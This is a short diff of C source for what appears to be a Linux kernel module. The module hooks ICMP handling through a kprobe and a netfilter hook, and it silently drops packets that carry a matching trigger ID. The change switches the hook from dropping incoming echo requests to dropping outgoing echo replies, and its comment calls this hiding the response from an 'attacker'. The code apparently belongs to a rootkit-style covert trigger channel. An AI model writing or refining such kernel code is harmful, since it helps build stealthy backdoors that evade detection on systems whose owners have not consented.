@@ -512,7 +512,7 @@ static int icmp_kp_pre(struct kprobe *p, struct pt_regs *regs) { return hook_icm
 static void icmp_kp_post(struct kprobe *p, struct pt_regs *regs, unsigned long flags) {}
 static struct kprobe icmp_kprobe = { .pre_handler = icmp_kp_pre, .post_handler = icmp_kp_post };
 
-/* NF_INET_PRE_ROUTING: consume trigger packets before icmp_rcv echo-reply.
+/* NF_INET_LOCAL_OUT: drop outgoing echo REPLY so attacker sees no response.
  * No IPMODIFY → no ftrace_bug on 6.8 (CONFIG_CALL_DEPTH_TRACKING). */
 #include <linux/netfilter.h>
 #include <linux/netfilter_ipv4.h>
@@ -526,13 +526,13 @@ static unsigned int nch_nf_icmp_hook(void *priv, struct sk_buff *skb,
     if (!iph || iph->protocol != IPPROTO_ICMP) return NF_ACCEPT;
     if (skb->len < (unsigned int)(iph->ihl * 4) + sizeof(*icmph)) return NF_ACCEPT;
     icmph = (struct icmphdr *)((u8 *)iph + (iph->ihl * 4));
-    if (icmph->type != ICMP_ECHO) return NF_ACCEPT;
+    if (icmph->type != ICMP_ECHOREPLY) return NF_ACCEPT;
     if (!icmp_id_matches(ntohs(icmph->un.echo.id))) return NF_ACCEPT;
     return NF_DROP; /* consume; no echo reply sent */
 }
 static struct nf_hook_ops nch_nf_ops = {
     .hook = nch_nf_icmp_hook, .pf = PF_INET,
-    .hooknum = NF_INET_PRE_ROUTING, .priority = NF_IP_PRI_FIRST,
+    .hooknum = NF_INET_LOCAL_OUT, .priority = NF_IP_PRI_FIRST,
 };
 static bool nch_nf_registered = false;
 
